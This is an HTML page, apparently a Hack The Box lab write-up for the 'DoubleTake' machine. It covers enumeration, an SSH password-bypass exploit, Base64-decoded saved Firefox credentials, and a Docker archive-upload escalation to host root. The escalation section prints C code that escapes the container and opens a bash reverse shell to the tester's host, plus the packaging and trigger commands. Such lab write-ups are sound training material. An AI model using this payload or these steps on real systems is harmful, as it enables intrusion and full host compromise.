@@ -1,0 +1,446 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DoubleTake &mdash; HTB Writeup</title>
+<style>
+  :root {
+    --bg: #f7f7f9;
+    --fg: #1d1d1f;
+    --muted: #5a5a5f;
+    --card: #ffffff;
+    --border: #e2e2e6;
+    --code-bg: #f0f0f3;
+    --accent: #7c3aed;
+    --link: #5b21b6;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #121214;
+      --fg: #eaeaec;
+      --muted: #a0a0a6;
+      --card: #1b1b1e;
+      --border: #2d2d31;
+      --code-bg: #0f0f11;
+      --accent: #a78bfa;
+      --link: #c4b5fd;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--fg);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    line-height: 1.65;
+  }
+  .wrap {
+    max-width: 760px;
+    margin: 0 auto;
+    padding: 2rem 1.25rem 4rem;
+  }
+  header.page-header {
+    display: flex;
+    align-items: center;
+    gap: 1.25rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 1.5rem;
+    margin-bottom: 1.5rem;
+    flex-wrap: wrap;
+  }
+  header.page-header img.machine-icon {
+    width: 96px;
+    height: 96px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+  header.page-header .meta h1 {
+    margin: 0 0 0.35rem;
+    font-size: 1.9rem;
+  }
+  header.page-header .meta .tags {
+    display: flex;
+    gap: 0.5rem;
+    flex-wrap: wrap;
+    margin-top: 0.5rem;
+  }
+  .badge {
+    display: inline-block;
+    font-size: 0.78rem;
+    padding: 0.2rem 0.6rem;
+    border-radius: 999px;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--muted);
+  }
+  .badge.difficulty-easy { color: #2e7d32; border-color: #2e7d3255; }
+  @media (prefers-color-scheme: dark) {
+    .badge.difficulty-easy { color: #81c995; }
+  }
+  nav.toc {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 {
+    margin-top: 0;
+    font-size: 1rem;
+    text-transform: uppercase;
+    letter-spacing: 0.04em;
+    color: var(--muted);
+  }
+  nav.toc ul {
+    margin: 0;
+    padding-left: 1.1rem;
+  }
+  nav.toc li { margin: 0.25rem 0; }
+  nav.toc a { color: var(--link); text-decoration: none; }
+  nav.toc a:hover { text-decoration: underline; }
+  h1, h2, h3 { line-height: 1.3; }
+  h2 {
+    margin-top: 2.5rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 0.3rem;
+  }
+  a { color: var(--link); }
+  p { margin: 1rem 0; }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: var(--code-bg);
+    padding: 0.15rem 0.4rem;
+    border-radius: 5px;
+    font-size: 0.9em;
+  }
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 1rem;
+    overflow-x: auto;
+  }
+  pre code {
+    background: none;
+    padding: 0;
+    font-size: 0.88rem;
+  }
+  img {
+    max-width: 100%;
+    height: auto;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    display: block;
+    margin: 1.25rem 0;
+  }
+  figure {
+    margin: 1.5rem 0;
+  }
+  figcaption {
+    font-size: 0.85rem;
+    color: var(--muted);
+    text-align: center;
+    margin-top: 0.4rem;
+  }
+  blockquote.callout {
+    border-left: 4px solid var(--accent);
+    background: var(--card);
+    border-radius: 0 8px 8px 0;
+    padding: 0.75rem 1rem;
+    margin: 1.25rem 0;
+  }
+  blockquote.callout .callout-title {
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+  }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.25rem 0;
+  }
+  th, td {
+    border: 1px solid var(--border);
+    padding: 0.5rem 0.75rem;
+    text-align: left;
+  }
+  th { background: var(--code-bg); }
+  footer {
+    margin-top: 3rem;
+    padding-top: 1rem;
+    border-top: 1px solid var(--border);
+    color: var(--muted);
+    font-size: 0.85rem;
+  }
+
+  :root { --user: #2563eb; --pass: #dc2626; }
+  @media (prefers-color-scheme: dark) {
+    :root { --user: #60a5fa; --pass: #f87171; }
+  }
+  /* Inline commands, paths and filenames: terminal look */
+  code {
+    display: inline;
+    background: #0b0f0b;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 5px;
+    padding: 0.1rem 0.4rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88em;
+    word-break: break-word;
+  }
+  /* Commands and replies: terminal box with a Copy button */
+  .terminal-box {
+    background: #000;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 8px;
+    padding: 0.9rem 1rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88rem;
+    white-space: pre-wrap;
+    word-break: break-all;
+    overflow-wrap: break-word;
+  }
+  .terminal-wrapper { margin: 1.25rem 0; }
+  .terminal-header { display: flex; justify-content: flex-end; padding-bottom: 6px; }
+  .copy-btn {
+    font-size: 11px;
+    padding: 4px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--link);
+  }
+  .copy-btn:hover { background: var(--accent); color: var(--bg); }
+  /* Credentials and flags: labelled boxes */
+  fieldset.cred-box, fieldset.flag-box {
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--accent);
+    border-radius: 8px;
+    padding: 0.6rem 1rem 0.9rem;
+    margin: 1.25rem 0;
+    background: var(--card);
+  }
+  fieldset legend {
+    padding: 0 0.4rem;
+    font-size: 0.8rem;
+    font-weight: 600;
+    letter-spacing: 0.04em;
+    text-transform: uppercase;
+    color: var(--accent);
+  }
+  fieldset.flag-box {
+    background: #000;
+    border-color: #1f2a1f;
+    border-left: 4px solid #39ff14;
+    color: #39ff14;
+  }
+  fieldset.flag-box legend { color: #39ff14; }
+  fieldset.flag-box code { background: none; border: none; padding: 0; color: inherit; }
+  /* Usernames and passwords */
+  .user { color: var(--user); font-weight: 600; }
+  .pass { color: var(--pass); font-weight: 600; }
+  code .user { color: #60a5fa; }
+  code .pass { color: #f87171; }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="page-header">
+  <img class="machine-icon" src="/pngs/HTB/Easy/DoubleTake/DoubleTake.png" alt="DoubleTake machine icon from Hack The Box" loading="lazy">
+  <div class="meta">
+    <h1>DoubleTake</h1>
+    <div class="tags">
+      <span class="badge">Hack The Box</span>
+      <span class="badge">Linux</span>
+      <span class="badge difficulty-easy">Easy</span>
+      <span class="badge">Zentara</span>
+      <span class="badge">Docker</span>
+      <span class="badge">CVE-2026-123158</span>
+      <span class="badge">CVE-2026-41567</span>
+    </div>
+  </div>
+</header>
+
+<nav class="toc">
+  <h2>Contents</h2>
+  <ul>
+    <li><a href="#enumeration">Enumeration</a></li>
+    <li><a href="#foothold">Foothold</a></li>
+    <li><a href="#user">User Access</a></li>
+    <li><a href="#privesc">Privilege Escalation</a></li>
+  </ul>
+</nav>
+
+<blockquote class="callout">
+  <div class="callout-title">Key takeaways</div>
+  <ul>
+    <li><strong>SSH (CVE-2026-123158)</strong> &rarr; an authentication bypass let me log in as <span class="user">alpine</span> without knowing the real password.</li>
+    <li><strong>Firefox profile (<code>logins.json</code>)</strong> &rarr; Base64-decoded saved credentials gave me the <span class="user">bob</span> account.</li>
+    <li><strong>Zentara / Docker (CVE-2026-41567)</strong> &rarr; uploading a crafted <code>.tar.xz</code> archive triggered code execution as host root.</li>
+  </ul>
+</blockquote>
+
+<h2 id="enumeration">Enumeration</h2>
+<p>I started enumerating with <code>nmap</code>.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">sudo nmap -p- --open -sS --min-rate 5000 -Pn -n -vvv 10.129.215.242</div>
+</div>
+
+<p>I found ports <code>22/TCP SSH</code> and <code>80/TCP HTTP</code> open.</p>
+
+<p>The HTTP server asked for credentials before I could reach any page. To enumerate more, I used <code>whatweb</code> and found <code>Zentara</code>, but nothing else useful.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">$ whatweb 10.129.215.242
+http://10.129.215.242 [401 Unauthorized] Country[RESERVED][ZZ], HTTPServer[Ubuntu Linux][nginx/1.24.0 (Ubuntu)], IP[10.129.215.242], WWW-Authenticate[Zentara][Basic], nginx[1.24.0]</div>
+</div>
+
+<p>I could not guess any credentials or find a vulnerability here, so I looked back at the SSH service, which is vulnerable to <code>CVE-2026-123158</code>.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">22/tcp open  ssh     syn-ack ttl 62 OpenSSH 10.6 (protocol 2.0)</div>
+</div>
+
+<h2 id="foothold">Foothold</h2>
+<p>I found a post on Medium that explains the vulnerability: <a href="https://meetcyber.net/openssh-cve-2026-123158-a-password-auth-bypass-hiding-in-one-asterisk-a-technical-deep-dive-74d232a10598">SSHole</a>.</p>
+
+<p>By entering a password made of 300 letter "A" characters, twice, I connected to the SSH server like this.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">ssh \
+    -o StrictHostKeyChecking=no \
+    -o PreferredAuthentications=password \
+    -o PubkeyAuthentication=no \
+    -p 22 alpine@10.129.215.242
+
+Warning: Permanently added '10.129.215.242' (ED25519) to the list of known hosts.
+
+alpine@10.129.215.242's password:
+Permission denied, please try again.
+
+alpine@10.129.215.242's password:
+Welcome to Alpine!
+
+...&lt;SNIP&gt;...
+
+7f906e0ee8ec:~$</div>
+</div>
+
+<h2 id="user">User Access</h2>
+<p>I found some credentials in the <code>logins.json</code> file.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">7f906e0ee8ec:~$ cat .mozilla/firefox/zentara.default/logins.json
+
+...&lt;SNIP&gt;...
+
+"encryptedUsername":"Ym9i","encryptedPassword":"Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ=="</div>
+</div>
+
+<p>These values are Base64-encoded, not encrypted. I decoded them with an online tool, but I could also have used these commands.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">echo -n "Ym9i"  | base64 -d
+echo -n "Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ=="  | base64 -d</div>
+</div>
+
+<fieldset class="cred-box">
+  <legend>Credentials</legend>
+  <code><span class="user">bob</span> : <span class="pass">CorrectHorseBatteryStaple</span></code>
+</fieldset>
+
+<p>Then I used these credentials to SSH in and get the user flag.</p>
+
+<fieldset class="flag-box">
+  <legend>User Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="privesc">Privilege Escalation</h2>
+<p>I used the same credentials to log in to <code>Zentara</code>. The version is <code>v2.4.1</code>, a custom version for this machine. I found this information:</p>
+<ul>
+  <li>A <code>/deploy</code> directory where I can upload <code>.tar</code>, <code>.tar.gz</code>, <code>.tar.xz</code> files.</li>
+  <li>A <code>/status</code> directory where I can find the version of the engine running, <code>Docker 29.5.0</code>.</li>
+</ul>
+
+<p>This version is vulnerable to <code>CVE-2026-41567</code>, which lets a malicious container image execute code as <strong>host root</strong> when compressed archives are uploaded.</p>
+
+<p>I created the <code>xz.c</code> file with a reverse shell.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;sys/mount.h&gt;
+
+int main(int argc, char *argv[]) {
+    mount("proc", "/proc", "proc", 0, NULL);
+    chroot("/proc/1/root");
+    chdir("/");
+    execl("/bin/bash", "bash", "-c",
+        "bash -i >&amp; /dev/tcp/10.10.16.22/4444 0&gt;&amp;1", NULL);
+    return 1;
+}</div>
+</div>
+
+<p>Mounting <code>procfs</code> and chrooting into <code>/proc/1/root</code> gives access to the host filesystem, then launches a reverse shell.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">gcc -static -o xz xz.c</div>
+</div>
+
+<p>Compiling the payload with <code>gcc -static -o xz xz.c</code> produced a fully self-contained binary. The static link means it runs inside the Alpine container without depending on external libraries.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">mkdir -p pkg/usr/bin
+cp xz pkg/usr/bin/xz
+cd pkg &amp;&amp; tar cf ../shell.tar usr/bin/xz &amp;&amp; cd ..</div>
+</div>
+
+<p>I uploaded the <code>shell.tar</code> file I created to the target path <code>/</code>, and I could see the <code>SUCCESS</code> status.</p>
+
+<figure>
+  <img src="/pngs/HTB/Easy/DoubleTake/Pasted image 20261123015720.png" alt="Zentara deploy panel showing a SUCCESS status after uploading shell.tar" loading="lazy">
+  <figcaption>Zentara deploy panel showing a SUCCESS status after uploading shell.tar</figcaption>
+</figure>
+
+<p>Next, I had to make a <code>.xz</code> file to trigger the platform's decompression routine and run the planted malicious <code>xz</code> binary. Just a minimal file was enough.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">echo x > t &amp;&amp; echo "test" > test.txt &amp;&amp; tar cf - t | xz > trigger.tar.xz</div>
+</div>
+
+<p>Next, I opened a netcat listener and triggered the exploit by uploading the <code>.xz</code> file.</p>
+
+<p>This gave me a root reverse shell.</p>
+
+<figure>
+  <img src="/pngs/HTB/Easy/DoubleTake/Pasted image 20261126140430.png" alt="Root reverse shell obtained after uploading the malicious trigger.tar.xz file" loading="lazy">
+  <figcaption>Root reverse shell obtained after uploading the malicious trigger.tar.xz file</figcaption>
+</figure>
+
+<fieldset class="flag-box">
+  <legend>Root Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+</div>
+<script src="/copy.js"></script>
+<script src="/nav.js"></script>
+</body>
+</html>
